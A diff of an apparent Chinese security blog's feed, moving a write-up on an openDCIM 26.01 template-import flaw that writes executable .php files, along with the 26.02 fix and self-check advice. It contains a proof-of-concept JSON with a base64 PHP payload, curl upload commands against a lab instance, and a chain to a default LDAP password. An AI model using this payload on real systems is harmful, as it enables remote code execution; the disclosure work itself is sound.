-<p>openDCIM 的设备模板导出成 JSON 再导回来时，图片字段是 data:image/...;base64,... 这样的串。26.01 的 ImportTemplate () 用正则从这段串里取类型当文件扩展名，再拼进文件名写进 assets/pictures 目录。把类型写成 image/php，落下来的就是一个 36 字节的 .php 文件，请求一下直接执行。26.02 换成了按 finfo 检测出的真实 MIME 取扩展名，同一份 JSON 只回一句 Import Error。</p>
-<p>下面把 26.01 官方镜像里的实测、两版代码的差别、这段写法从 2018 年留到 26.01 的经过和自查办法列出来。</p>
-<a id="more"></a>
-<h2 id="导入模板时文件名里的扩展名是从-data-uri-里抠的"><a class="anchor" href="#导入模板时文件名里的扩展名是从-data-uri-里抠的">#</a> 导入模板时，文件名里的扩展名是从 data URI 里抠的</h2>
-<p>openDCIM 的设备模板页上有个 Import Template 按钮，把导出的 JSON 用 multipart 的 templateFile 字段 POST 回 device_templates.php。JSON 里的 FrontPictureFile、RearPictureFile 是 data:image/...;base64,... 这样的串，导出的函数会把 picturepath 里的图片读出来，用 pathinfo 的扩展名拼成这个格式，所以模板里出现 data URI 是正常用法。导入走 ImportTemplate ()，26.01 里是这么拆的：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// classes/DeviceTemplate.class.php:544 (26.01)</span></span><br><span class="line"><span class="keyword">if</span>($template-&gt;FrontPictureFile!=<span class="string">&#x27;&#x27;</span> &amp;&amp; preg_match(<span class="string">&quot;/^data/i&quot;</span>,$template-&gt;FrontPictureFile))&#123;</span><br><span class="line">    preg_match(<span class="string">&quot;/image\/([a-zA-Z0-9]&#123;1,5&#125;)/i&quot;</span>,$template-&gt;FrontPictureFile,$ext_matches);</span><br><span class="line">    ...</span><br><span class="line">    $frontfilename=filter_var(<span class="string">&quot;<span class="subst">&#123;$templatefile-&gt;ManufacturerID&#125;</span>.<span class="subst">&#123;$templatefile-&gt;ManufacturerName&#125;</span>-<span class="subst">&#123;$templatefile-&gt;Model&#125;</span>-FRONT.<span class="subst">&#123;$ext_matches[1]&#125;</span>&quot;</span>, FILTER_SANITIZE_STRING, FILTER_FLAG_NO_ENCODE_QUOTES | FILTER_FLAG_STRIP_LOW);</span><br></pre></td></tr></table></figure>
-<p>正则从 data URI 里取到 MIME 的类型部分，直接当文件名后缀。 <code>data:image/php;base64,</code>  拿到的就是 php，文件名是  <code>&#123;ManufacturerID&#125;.&#123;ManufacturerName&#125;-&#123;Model&#125;-FRONT.php</code> 。等模板、slot、port 都建完，函数结尾把 base64 解码的字节写进 picturepath（默认 assets/pictures/）：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// classes/DeviceTemplate.class.php:673-676 (26.01)</span></span><br><span class="line">$path=$config-&gt;ParameterArray[<span class="string">&#x27;picturepath&#x27;</span>];</span><br><span class="line"><span class="keyword">if</span>($front_file &amp;&amp; !is_file($path.DIRECTORY_SEPARATOR.$frontfilename))&#123;</span><br><span class="line">    file_put_contents($path.DIRECTORY_SEPARATOR.$frontfilename, $front_file);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>模板记录里的 FrontPictureFile 存的是刚拼出来的文件名，页面用 picturepath 拼  <code>&lt;img src&gt;</code> ，于是得到一个 web 根下 assets/pictures/1.xxx-FRONT.php 的地址，能访问到就能执行。RearPictureFile 走的是同一段正则、同一套写法。</p>
-<h2 id="导入过程中还发生了什么"><a class="anchor" href="#导入过程中还发生了什么">#</a> 导入过程中还发生了什么</h2>
-<p>json_decode 之后，ManufacturerName 先拿去查厂商，没有就新建一个；接着  <code>foreach($template as $prop =&gt; $val)&#123; $template-&gt;$prop=$templatefile-&gt;$prop; &#125;</code>  把 JSON 里的每个字段灌进 DeviceTemplate 对象，然后才是前面那段 data URI 的处理；再往后是 CreateTemplate ()、slots、ports、powerports 依次入库，结尾写图片文件。</p>
-<p>顺序上有两点会卡人。CreateTemplate () 失败的时候（最常见是同厂商同型号的模板已经存在）函数会直接 return，图片那两行根本走不到，所以每次试都要换一个 Model 或 ManufacturerName。另外写文件前会先 is_file () 看一眼，目标同名文件已存在就跳过、不覆盖，一个名字只能用一次。</p>
-<p>拿到的文件名里，ManufacturerID 是整数，ManufacturerName 和 Model 来自 JSON，中间只过了一遍 FILTER_SANITIZE_STRING 和空格换连字符，没有一个字符取自 URL 参数，所以不用考虑转义，能写什么就是什么。</p>
-<h2 id="官方镜像里打一遍"><a class="anchor" href="#官方镜像里打一遍">#</a> 官方镜像里打一遍</h2>
-<p>靶场用官方镜像 opendcim/opendcim:26.01（Apache、PHP 8.1、MariaDB 10.11），按 wiki 的方式装完，用 dcim 账号登录。模板 JSON 里只动 ManufacturerName、Model 和 FrontPictureFile 三个字段：</p>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;ManufacturerName&quot;</span>:<span class="string">&quot;AcmePOC&quot;</span>,<span class="attr">&quot;Model&quot;</span>:<span class="string">&quot;RCE2&quot;</span>,<span class="attr">&quot;Height&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;Weight&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;Wattage&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;DeviceType&quot;</span>:<span class="string">&quot;Server&quot;</span>,<span class="attr">&quot;PSCount&quot;</span>:<span class="number">0</span>,<span class="attr">&quot;NumPorts&quot;</span>:<span class="number">0</span>,<span class="attr">&quot;Notes&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="attr">&quot;FrontPictureFile&quot;</span>:<span class="string">&quot;data:image/php;base64,PD9waHAgZWNobyAnUE9DX1JDRV8yNjAxOicuKDcqNyk7ID8+&quot;</span>,<span class="attr">&quot;RearPictureFile&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="attr">&quot;ChassisSlots&quot;</span>:<span class="number">0</span>,<span class="attr">&quot;RearChassisSlots&quot;</span>:<span class="number">0</span>,<span class="attr">&quot;SNMPVersion&quot;</span>:<span class="string">&quot;2c&quot;</span>,<span class="attr">&quot;GlobalID&quot;</span>:<span class="number">0</span>,<span class="attr">&quot;slots&quot;</span>:[],<span class="attr">&quot;ports&quot;</span>:[]&#125;</span><br></pre></td></tr></table></figure>
-<p>带 WriteAccess 的 cookie 之后，两个请求就够，字段名 templateFile 的 Content-Type 写什么无所谓：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -b cookie.txt -F <span class="string">&#x27;templateFile=@poc.json;type=text/xml&#x27;</span> http://127.0.0.1:8082/device_templates.php</span><br><span class="line">curl -i http://127.0.0.1:8082/assets/pictures/1.AcmePOC-RCE2-FRONT.php</span><br></pre></td></tr></table></figure>
-<p>POST 到 /device_templates.php 返回 Template File Imported，assets/pictures/ 下面多出 1.AcmePOC-RCE2-FRONT.php（36 字节），GET 它输出  <code>POC_RCE_2601:49</code> 。把类型串换成 image/phtml，文件名就成了 .phtml，官方镜像的 Apache 同样会执行。同一个请求换成合法的 data:image/png;base64，落下来的是 1.AcmePOC-Png1-FRONT.png，GET 回 200、image/png、70 字节，改写类型串和正常导图片走的是同一条代码路径。</p>
-<p>有个前置条件要说清楚：picturepath 的目录得存在，而且 www-data 可写。镜像全新装完没有 assets/pictures 这个目录，preflight.inc.php 把它列在要检查的目录清单里，但不负责建。目录不在的时候，导入照样回 Template File Imported，模板也进了库，file_put_contents 那一步静默失败，什么都没有写，Apache 的 error.log 里也没留下记录。所以这条链要求对方上线过图片，或者目录被手工建过。上传设备图片走的是 uploadifive.php 那条路，token 校验和它自己的检查都在，目标和 ImportTemplate 是同一个目录，把图片功能用过一次的部署就满足了这一点。26.02 对写不进去的情况改成报 Import Warning，log 里是 Front image could not be saved。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2027/01/1798754852844-ynqhz-fig1.png?v=1" alt="模板导入：data URI 里的类型被当成扩展名，一路写到 assets/pictures 下的 .php" /></p>
-<h2 id="谁能碰这个功能"><a class="anchor" href="#谁能碰这个功能">#</a> 谁能碰这个功能</h2>
-<p>device_templates.php 第 46 行的门槛只有 $person-&gt;WriteAccess，带 WriteAccess 的账号都行，不要求 SiteAdmin。同一个文件第 75 行的上传检查写成了 $_FILES ['templateFile']['type']='text/xml'，单等号，在 PHP 里是赋值，条件永远成立，Content-Type 写什么都不影响这个分支。页面 HTML 里那个 token 是给 uploadifive 图片上传用的，导入这条分支从头到尾没有读过 token，所以一个带着 WriteAccess 的登录态，被诱导提交一个跨站表单也能触发这次导入。把这条链接在默认 LDAP 口令那条路径（<a href="https://blog.wxl.pw/2026/12/31/opendcim-ldap-debug-password-default-2602/">前一篇</a>）后面，就是从没有登录到写文件执行。</p>
-<h2 id="2602-换成按-mime-取后缀"><a class="anchor" href="#2602-换成按-mime-取后缀">#</a> 26.02 换成按 MIME 取后缀</h2>
-<p>26.02 的 release notes 里有一行 Security fix for hostile device templates，对应提交是 11ef6307（2026-11-21），只改了 classes/DeviceTemplate.class.php。核心是新增的 ValidateImportImage ()（Front、Rear 两段重复代码也顺手合成了一个 foreach）；ImportTemplate 开头还补了 is_object ($templatefile) 和 isset 检查，坏 JSON 回 Template file is not valid。</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 26.02, classes/DeviceTemplate.class.php:754</span></span><br><span class="line">$allowed = <span class="keyword">array</span>(<span class="string">&#x27;image/jpeg&#x27;</span>=&gt;<span class="string">&#x27;jpg&#x27;</span>,<span class="string">&#x27;image/png&#x27;</span>=&gt;<span class="string">&#x27;png&#x27;</span>,<span class="string">&#x27;image/gif&#x27;</span>=&gt;<span class="string">&#x27;gif&#x27;</span>,<span class="string">&#x27;image/svg+xml&#x27;</span>=&gt;<span class="string">&#x27;svg&#x27;</span>);</span><br><span class="line"><span class="keyword">if</span>(!preg_match(<span class="string">&#x27;#^data:image/[a-z0-9.+-]&#123;1,20&#125;;base64,([A-Za-z0-9+/=\s]+)$#i&#x27;</span>, $dataUri, $m)) <span class="keyword">return</span> __(<span class="string">&#x27;Invalid image data in template file&#x27;</span>);</span><br><span class="line">$bytes = base64_decode($m[<span class="number">1</span>], <span class="literal">true</span>);</span><br><span class="line">$mime = (<span class="keyword">new</span> finfo(FILEINFO_MIME_TYPE))-&gt;buffer($bytes);</span><br><span class="line"><span class="keyword">if</span>(!<span class="keyword">isset</span>($allowed[$mime])) <span class="keyword">return</span> __(<span class="string">&#x27;Unsupported image type in template file&#x27;</span>);</span><br></pre></td></tr></table></figure>
-<p>它把 data URI 的形状用正则卡死，strict base64 解码、超过 2MB 拒，用 finfo 读真实 MIME 只放 jpeg、png、gif、svg 四种，非 SVG 的要过 getimagesizefromstring 的 MIME 对比，SVG 还过 enshrined/svgSanitize。文件名只用白名单字符加检测出的扩展名（<span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML"><semantics><mrow><mi>a</mi><mi>l</mi><mi>l</mi><mi>o</mi><mi>w</mi><mi>e</mi><mi>d</mi><mo stretchy="false">[</mo></mrow><annotation encoding="application/x-tex">allowed[</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:1em;vertical-align:-0.25em;"></span><span class="mord mathdefault">a</span><span class="mord mathdefault" style="margin-right:0.01968em;">l</span><span class="mord mathdefault" style="margin-right:0.01968em;">l</span><span class="mord mathdefault">o</span><span class="mord mathdefault" style="margin-right:0.02691em;">w</span><span class="mord mathdefault">e</span><span class="mord mathdefault">d</span><span class="mopen">[</span></span></span></span>mime]），写入挪到 realpath (picturepath) 里用 fopen ('xb')，写不进会报 Import Warning 和 Front image could not be saved。同一份 JSON 打 26.02 的 /device_templates.php，回的是 Import Error，log 里是 Unsupported image type in template file。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2027/01/1798754861761-il56d-fig3.png?v=1" alt="26.02 ValidateImportImage() 的五道检查，按 finfo 检出的 MIME 取扩展名" /></p>
-<h2 id="存在了多久"><a class="anchor" href="#存在了多久">#</a> 存在了多久</h2>
-<p>git log -S 能翻到这段 data URI 解析的出处：60dc8efb，2018-01-27 的 Initial commit for changing out the import/export functions。之后 2018-09 的 #976 把 picturepath 改成可配置，2019-04 的 c8d27894 改了文件名里非法字符的处理，取扩展名这一段没动过。26.01 的提交停在 2026-10-26（d0225ec），26.02 是 2026-12-23 发的（4f66a78）。2018 年到 26.01 之间发布的版本都是这个写法，26.02 才开始校验真实类型，中间这些年没有别的提交动过取扩展名的那几行。修它的提交说明里写的是 Add in better file validation to prevent unwanted garbage from being able to be uploaded by things like ARTEX。release note 只有这一句，没有单独的 GHSA 或 CVE，也没搜到公开的复现或分析。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2027/01/1798754857308-lzs7a-fig2.png?v=1" alt="取扩展名的几行从 2018 年放到 26.01：60dc8efb 引入，11ef6307 修掉" /></p>
-<h2 id="自查"><a class="anchor" href="#自查">#</a> 自查</h2>
-<p>看版本，26.02 之前的都在影响范围里。在 device_templates 页面导出一份模板，FrontPictureFile 是 data:image/... 开头就说明这一版的导入导出走的就是这个格式。看目录，assets/pictures 下应该只有 jpg、png、gif、svg 四种后缀，出现 .php、.phtml 这类先查出来历，用 find 扫一遍最快。看库，fac_DeviceTemplate 里 FrontPictureFile 或 RearPictureFile 以 .php 结尾的记录就是导入留下的痕迹。能升级就升到 26.02，暂时升不了的，把 ImportTemplate 里取扩展名的那行换成固定白名单也行。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>RCE</tag>
-        <tag>openDCIM</tag>
-        <tag>PHP</tag>
-        <tag>文件上传</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>OpenPanel webhook JS 模板沙箱第四次绕过与 3.38.0 下线处理</title>
     <url>/2026/12/26/openpanel-js-template-sandbox-4th-escape/</url>
     <content><![CDATA[<h2 id="漏洞背景"><a class="anchor" href="#漏洞背景">#</a> 漏洞背景</h2>
@@ -4947,6 +4899,54 @@
       </tags>
   </entry>
   <entry>
+    <title>openDCIM 的模板导入把 data URI 里的类型当成图片后缀，图片目录里多出一个 .php 文件</title>
+    <url>/2026/12/31/opendcim-template-import-data-uri-extension-php-write/</url>
+    <content><![CDATA[<h2 id="opendcim-的模板导入把-data-uri-里的类型当成图片后缀图片目录里多出一个-php-文件"><a class="anchor" href="#opendcim-的模板导入把-data-uri-里的类型当成图片后缀图片目录里多出一个-php-文件">#</a> openDCIM 的模板导入把 data URI 里的类型当成图片后缀，图片目录里多出一个 .php 文件</h2>
+<p>openDCIM 的设备模板导出成 JSON 再导回来时，图片字段是 data:image/...;base64,... 这样的串。26.01 的 ImportTemplate () 用正则从这段串里取类型当文件扩展名，再拼进文件名写进 assets/pictures 目录。把类型写成 image/php，落下来的就是一个 36 字节的 .php 文件，请求一下直接执行。26.02 换成了按 finfo 检测出的真实 MIME 取扩展名，同一份 JSON 只回一句 Import Error。</p>
+<p>下面把 26.01 官方镜像里的实测、两版代码的差别、这段写法从 2018 年留到 26.01 的经过和自查办法列出来。</p>
+<a id="more"></a>
+<h2 id="导入模板时文件名里的扩展名是从-data-uri-里抠的"><a class="anchor" href="#导入模板时文件名里的扩展名是从-data-uri-里抠的">#</a> 导入模板时，文件名里的扩展名是从 data URI 里抠的</h2>
+<p>openDCIM 的设备模板页上有个 Import Template 按钮，把导出的 JSON 用 multipart 的 templateFile 字段 POST 回 device_templates.php。JSON 里的 FrontPictureFile、RearPictureFile 是 data:image/...;base64,... 这样的串，导出的函数会把 picturepath 里的图片读出来，用 pathinfo 的扩展名拼成这个格式，所以模板里出现 data URI 是正常用法。导入走 ImportTemplate ()，26.01 里是这么拆的：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// classes/DeviceTemplate.class.php:544 (26.01)</span></span><br><span class="line"><span class="keyword">if</span>($template-&gt;FrontPictureFile!=<span class="string">&#x27;&#x27;</span> &amp;&amp; preg_match(<span class="string">&quot;/^data/i&quot;</span>,$template-&gt;FrontPictureFile))&#123;</span><br><span class="line">    preg_match(<span class="string">&quot;/image\/([a-zA-Z0-9]&#123;1,5&#125;)/i&quot;</span>,$template-&gt;FrontPictureFile,$ext_matches);</span><br><span class="line">    ...</span><br><span class="line">    $frontfilename=filter_var(<span class="string">&quot;<span class="subst">&#123;$templatefile-&gt;ManufacturerID&#125;</span>.<span class="subst">&#123;$templatefile-&gt;ManufacturerName&#125;</span>-<span class="subst">&#123;$templatefile-&gt;Model&#125;</span>-FRONT.<span class="subst">&#123;$ext_matches[1]&#125;</span>&quot;</span>, FILTER_SANITIZE_STRING, FILTER_FLAG_NO_ENCODE_QUOTES | FILTER_FLAG_STRIP_LOW);</span><br></pre></td></tr></table></figure>
+<p>正则从 data URI 里取到 MIME 的类型部分，直接当文件名后缀。 <code>data:image/php;base64,</code>  拿到的就是 php，文件名是  <code>&#123;ManufacturerID&#125;.&#123;ManufacturerName&#125;-&#123;Model&#125;-FRONT.php</code> 。等模板、slot、port 都建完，函数结尾把 base64 解码的字节写进 picturepath（默认 assets/pictures/）：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// classes/DeviceTemplate.class.php:673-676 (26.01)</span></span><br><span class="line">$path=$config-&gt;ParameterArray[<span class="string">&#x27;picturepath&#x27;</span>];</span><br><span class="line"><span class="keyword">if</span>($front_file &amp;&amp; !is_file($path.DIRECTORY_SEPARATOR.$frontfilename))&#123;</span><br><span class="line">    file_put_contents($path.DIRECTORY_SEPARATOR.$frontfilename, $front_file);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>模板记录里的 FrontPictureFile 存的是刚拼出来的文件名，页面用 picturepath 拼  <code>&lt;img src&gt;</code> ，于是得到一个 web 根下 assets/pictures/1.xxx-FRONT.php 的地址，能访问到就能执行。RearPictureFile 走的是同一段正则、同一套写法。</p>
+<h2 id="导入过程中还发生了什么"><a class="anchor" href="#导入过程中还发生了什么">#</a> 导入过程中还发生了什么</h2>
+<p>json_decode 之后，ManufacturerName 先拿去查厂商，没有就新建一个；接着  <code>foreach($template as $prop =&gt; $val)&#123; $template-&gt;$prop=$templatefile-&gt;$prop; &#125;</code>  把 JSON 里的每个字段灌进 DeviceTemplate 对象，然后才是前面那段 data URI 的处理；再往后是 CreateTemplate ()、slots、ports、powerports 依次入库，结尾写图片文件。</p>
+<p>顺序上有两点会卡人。CreateTemplate () 失败的时候（最常见是同厂商同型号的模板已经存在）函数会直接 return，图片那两行根本走不到，所以每次试都要换一个 Model 或 ManufacturerName。另外写文件前会先 is_file () 看一眼，目标同名文件已存在就跳过、不覆盖，一个名字只能用一次。</p>
+<p>拿到的文件名里，ManufacturerID 是整数，ManufacturerName 和 Model 来自 JSON，中间只过了一遍 FILTER_SANITIZE_STRING 和空格换连字符，没有一个字符取自 URL 参数，所以不用考虑转义，能写什么就是什么。</p>
+<h2 id="官方镜像里打一遍"><a class="anchor" href="#官方镜像里打一遍">#</a> 官方镜像里打一遍</h2>
+<p>靶场用官方镜像 opendcim/opendcim:26.01（Apache、PHP 8.1、MariaDB 10.11），按 wiki 的方式装完，用 dcim 账号登录。模板 JSON 里只动 ManufacturerName、Model 和 FrontPictureFile 三个字段：</p>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;<span class="attr">&quot;ManufacturerName&quot;</span>:<span class="string">&quot;AcmePOC&quot;</span>,<span class="attr">&quot;Model&quot;</span>:<span class="string">&quot;RCE2&quot;</span>,<span class="attr">&quot;Height&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;Weight&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;Wattage&quot;</span>:<span class="number">1</span>,<span class="attr">&quot;DeviceType&quot;</span>:<span class="string">&quot;Server&quot;</span>,<span class="attr">&quot;PSCount&quot;</span>:<span class="number">0</span>,<span class="attr">&quot;NumPorts&quot;</span>:<span class="number">0</span>,<span class="attr">&quot;Notes&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="attr">&quot;FrontPictureFile&quot;</span>:<span class="string">&quot;data:image/php;base64,PD9waHAgZWNobyAnUE9DX1JDRV8yNjAxOicuKDcqNyk7ID8+&quot;</span>,<span class="attr">&quot;RearPictureFile&quot;</span>:<span class="string">&quot;&quot;</span>,<span class="attr">&quot;ChassisSlots&quot;</span>:<span class="number">0</span>,<span class="attr">&quot;RearChassisSlots&quot;</span>:<span class="number">0</span>,<span class="attr">&quot;SNMPVersion&quot;</span>:<span class="string">&quot;2c&quot;</span>,<span class="attr">&quot;GlobalID&quot;</span>:<span class="number">0</span>,<span class="attr">&quot;slots&quot;</span>:[],<span class="attr">&quot;ports&quot;</span>:[]&#125;</span><br></pre></td></tr></table></figure>
+<p>带 WriteAccess 的 cookie 之后，两个请求就够，字段名 templateFile 的 Content-Type 写什么无所谓：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">curl -b cookie.txt -F <span class="string">&#x27;templateFile=@poc.json;type=text/xml&#x27;</span> http://127.0.0.1:8082/device_templates.php</span><br><span class="line">curl -i http://127.0.0.1:8082/assets/pictures/1.AcmePOC-RCE2-FRONT.php</span><br></pre></td></tr></table></figure>
+<p>POST 到 /device_templates.php 返回 Template File Imported，assets/pictures/ 下面多出 1.AcmePOC-RCE2-FRONT.php（36 字节），GET 它输出  <code>POC_RCE_2601:49</code> 。把类型串换成 image/phtml，文件名就成了 .phtml，官方镜像的 Apache 同样会执行。同一个请求换成合法的 data:image/png;base64，落下来的是 1.AcmePOC-Png1-FRONT.png，GET 回 200、image/png、70 字节，改写类型串和正常导图片走的是同一条代码路径。</p>
+<p>有个前置条件要说清楚：picturepath 的目录得存在，而且 www-data 可写。镜像全新装完没有 assets/pictures 这个目录，preflight.inc.php 把它列在要检查的目录清单里，但不负责建。目录不在的时候，导入照样回 Template File Imported，模板也进了库，file_put_contents 那一步静默失败，什么都没有写，Apache 的 error.log 里也没留下记录。所以这条链要求对方上线过图片，或者目录被手工建过。上传设备图片走的是 uploadifive.php 那条路，token 校验和它自己的检查都在，目标和 ImportTemplate 是同一个目录，把图片功能用过一次的部署就满足了这一点。26.02 对写不进去的情况改成报 Import Warning，log 里是 Front image could not be saved。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2027/01/1798754852844-ynqhz-fig1.png?v=1" alt="模板导入：data URI 里的类型被当成扩展名，一路写到 assets/pictures 下的 .php" /></p>
+<h2 id="谁能碰这个功能"><a class="anchor" href="#谁能碰这个功能">#</a> 谁能碰这个功能</h2>
+<p>device_templates.php 第 46 行的门槛只有 $person-&gt;WriteAccess，带 WriteAccess 的账号都行，不要求 SiteAdmin。同一个文件第 75 行的上传检查写成了 $_FILES ['templateFile']['type']='text/xml'，单等号，在 PHP 里是赋值，条件永远成立，Content-Type 写什么都不影响这个分支。页面 HTML 里那个 token 是给 uploadifive 图片上传用的，导入这条分支从头到尾没有读过 token，所以一个带着 WriteAccess 的登录态，被诱导提交一个跨站表单也能触发这次导入。把这条链接在默认 LDAP 口令那条路径（<a href="https://blog.wxl.pw/2026/12/31/opendcim-ldap-debug-password-default-2602/">前一篇</a>）后面，就是从没有登录到写文件执行。</p>
+<h2 id="2602-换成按-mime-取后缀"><a class="anchor" href="#2602-换成按-mime-取后缀">#</a> 26.02 换成按 MIME 取后缀</h2>
+<p>26.02 的 release notes 里有一行 Security fix for hostile device templates，对应提交是 11ef6307（2026-11-21），只改了 classes/DeviceTemplate.class.php。核心是新增的 ValidateImportImage ()（Front、Rear 两段重复代码也顺手合成了一个 foreach）；ImportTemplate 开头还补了 is_object ($templatefile) 和 isset 检查，坏 JSON 回 Template file is not valid。</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="comment">// 26.02, classes/DeviceTemplate.class.php:754</span></span><br><span class="line">$allowed = <span class="keyword">array</span>(<span class="string">&#x27;image/jpeg&#x27;</span>=&gt;<span class="string">&#x27;jpg&#x27;</span>,<span class="string">&#x27;image/png&#x27;</span>=&gt;<span class="string">&#x27;png&#x27;</span>,<span class="string">&#x27;image/gif&#x27;</span>=&gt;<span class="string">&#x27;gif&#x27;</span>,<span class="string">&#x27;image/svg+xml&#x27;</span>=&gt;<span class="string">&#x27;svg&#x27;</span>);</span><br><span class="line"><span class="keyword">if</span>(!preg_match(<span class="string">&#x27;#^data:image/[a-z0-9.+-]&#123;1,20&#125;;base64,([A-Za-z0-9+/=\s]+)$#i&#x27;</span>, $dataUri, $m)) <span class="keyword">return</span> __(<span class="string">&#x27;Invalid image data in template file&#x27;</span>);</span><br><span class="line">$bytes = base64_decode($m[<span class="number">1</span>], <span class="literal">true</span>);</span><br><span class="line">$mime = (<span class="keyword">new</span> finfo(FILEINFO_MIME_TYPE))-&gt;buffer($bytes);</span><br><span class="line"><span class="keyword">if</span>(!<span class="keyword">isset</span>($allowed[$mime])) <span class="keyword">return</span> __(<span class="string">&#x27;Unsupported image type in template file&#x27;</span>);</span><br></pre></td></tr></table></figure>
+<p>它把 data URI 的形状用正则卡死，strict base64 解码、超过 2MB 拒，用 finfo 读真实 MIME 只放 jpeg、png、gif、svg 四种，非 SVG 的要过 getimagesizefromstring 的 MIME 对比，SVG 还过 enshrined/svgSanitize。文件名只用白名单字符加检测出的扩展名（<span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML"><semantics><mrow><mi>a</mi><mi>l</mi><mi>l</mi><mi>o</mi><mi>w</mi><mi>e</mi><mi>d</mi><mo stretchy="false">[</mo></mrow><annotation encoding="application/x-tex">allowed[</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:1em;vertical-align:-0.25em;"></span><span class="mord mathdefault">a</span><span class="mord mathdefault" style="margin-right:0.01968em;">l</span><span class="mord mathdefault" style="margin-right:0.01968em;">l</span><span class="mord mathdefault">o</span><span class="mord mathdefault" style="margin-right:0.02691em;">w</span><span class="mord mathdefault">e</span><span class="mord mathdefault">d</span><span class="mopen">[</span></span></span></span>mime]），写入挪到 realpath (picturepath) 里用 fopen ('xb')，写不进会报 Import Warning 和 Front image could not be saved。同一份 JSON 打 26.02 的 /device_templates.php，回的是 Import Error，log 里是 Unsupported image type in template file。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2027/01/1798754861761-il56d-fig3.png?v=1" alt="26.02 ValidateImportImage() 的五道检查，按 finfo 检出的 MIME 取扩展名" /></p>
+<h2 id="存在了多久"><a class="anchor" href="#存在了多久">#</a> 存在了多久</h2>
+<p>git log -S 能翻到这段 data URI 解析的出处：60dc8efb，2018-01-27 的 Initial commit for changing out the import/export functions。之后 2018-09 的 #976 把 picturepath 改成可配置，2019-04 的 c8d27894 改了文件名里非法字符的处理，取扩展名这一段没动过。26.01 的提交停在 2026-10-26（d0225ec），26.02 是 2026-12-23 发的（4f66a78）。2018 年到 26.01 之间发布的版本都是这个写法，26.02 才开始校验真实类型，中间这些年没有别的提交动过取扩展名的那几行。修它的提交说明里写的是 Add in better file validation to prevent unwanted garbage from being able to be uploaded by things like ARTEX。release note 只有这一句，没有单独的 GHSA 或 CVE，也没搜到公开的复现或分析。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2027/01/1798754857308-lzs7a-fig2.png?v=1" alt="取扩展名的几行从 2018 年放到 26.01：60dc8efb 引入，11ef6307 修掉" /></p>
+<h2 id="自查"><a class="anchor" href="#自查">#</a> 自查</h2>
+<p>看版本，26.02 之前的都在影响范围里。在 device_templates 页面导出一份模板，FrontPictureFile 是 data:image/... 开头就说明这一版的导入导出走的就是这个格式。看目录，assets/pictures 下应该只有 jpg、png、gif、svg 四种后缀，出现 .php、.phtml 这类先查出来历，用 find 扫一遍最快。看库，fac_DeviceTemplate 里 FrontPictureFile 或 RearPictureFile 以 .php 结尾的记录就是导入留下的痕迹。能升级就升到 26.02，暂时升不了的，把 ImportTemplate 里取扩展名的那行换成固定白名单也行。</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>RCE</tag>
+        <tag>openDCIM</tag>
+        <tag>PHP</tag>
+        <tag>文件上传</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>AAD 分两次传，OpenSSL 3.5.10 的 CCM 只认证了后一段</title>
     <url>/2026/12/30/openssl-ccm-aad-split-nonce-truncation-3510/</url>
     <content><![CDATA[<h2 id="两段-aadtag-只认后一段"><a class="anchor" href="#两段-aadtag-只认后一段">#</a> 两段 AAD，tag 只认后一段</h2>
@@ -5016,352 +5016,6 @@
         <tag>漏洞分析</tag>
         <tag>CVE-2026-107495</tag>
         <tag>CVE-2026-72896</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>OpenWrt uhttpd /ubus list 里的 NULL cookie 越界写与链式回写</title>
-    <url>/2026/12/23/openwrt-uhttpd-ubus-list-null-cookie-19-round-chain/</url>
-    <content><![CDATA[<h2 id="一次没有响应的-ubus-list-请求"><a class="anchor" href="#一次没有响应的-ubus-list-请求">#</a> 一次没有响应的 /ubus list 请求</h2>
-<p>12 月 13 日 OpenWrt 公开了 GHSA-788h-w5m4-j5xv：uhttpd 的  <code>/ubus</code>   <code>list</code>  方法存在越界写，25.12.7（12-21 发布）随 uhttpd  <code>2026.11.05~93b05e0b</code>  修复，目前尚未分配 CVE 编号。公开分析已经指出根因在于  <code>uh_ubus_list_cb()</code>  对每个 signature method 调用  <code>blobmsg_open_table()</code>  后没有检查返回值，响应增长到 16 MiB 后， <code>blobmsg_close_table(buf, NULL)</code>  会把  <code>NULL</code>  当成偏移量还原为  <code>buf-&gt;buf - 0x01234567</code> ，再改写 4 个字节。不过多数文章停留在描述越界写本身，缺少具体数值。</p>
